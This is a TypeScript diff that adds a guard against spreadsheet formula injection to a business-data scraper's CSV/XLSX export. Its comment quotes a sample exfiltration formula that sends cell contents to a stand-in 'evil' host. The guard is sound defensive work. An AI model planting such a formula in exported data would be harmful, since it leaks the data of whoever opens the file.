@@ -38,6 +38,22 @@ function coreFieldValue(result: HydratedDocument<IScrapeResult>, field: ScrapeFi
   }
 }
 
+// CSV/XLSX formula-injection guard (OWASP-standard mitigation). Core fields
+// come from scraped Maps/Places data and enrichment fields come from
+// arbitrary third-party business websites via the AI extraction step — both
+// are attacker-influenceable content that Excel/Sheets would otherwise
+// interpret as a live formula (e.g. an ownerEmail of
+// `=HYPERLINK("http://evil/leak?"&A1)`). Prefixing with a single quote
+// forces spreadsheet apps to treat the value as inert text.
+const FORMULA_TRIGGER_CHARS = new Set(["=", "+", "-", "@", "\t", "\r"]);
+
+function sanitizeForSpreadsheet(value: string): string {
+  if (value.length > 0 && FORMULA_TRIGGER_CHARS.has(value[0])) {
+    return `'${value}`;
+  }
+  return value;
+}
+
 export function buildExportRow(
   result: HydratedDocument<IScrapeResult>,
   columns: ExportColumn[]
@@ -45,22 +61,24 @@ export function buildExportRow(
   const row: Record<string, string> = {};
 
   for (const col of columns) {
+    let value: string;
     switch (col.key) {
       case "enrichment.ownerName":
-        row[col.key] = result.enrichment?.ownerName ?? "";
+        value = result.enrichment?.ownerName ?? "";
         break;
       case "enrichment.ownerEmail":
-        row[col.key] = result.enrichment?.ownerEmail ?? "";
+        value = result.enrichment?.ownerEmail ?? "";
         break;
       case "enrichment.ownerPhone":
-        row[col.key] = result.enrichment?.ownerPhone ?? "";
+        value = result.enrichment?.ownerPhone ?? "";
         break;
       case "enrichment.confidence":
-        row[col.key] = result.enrichment?.confidence ?? "";
+        value = result.enrichment?.confidence ?? "";
         break;
       default:
-        row[col.key] = coreFieldValue(result, col.key as ScrapeField);
+        value = coreFieldValue(result, col.key as ScrapeField);
     }
+    row[col.key] = sanitizeForSpreadsheet(value);
   }
 
   return row;
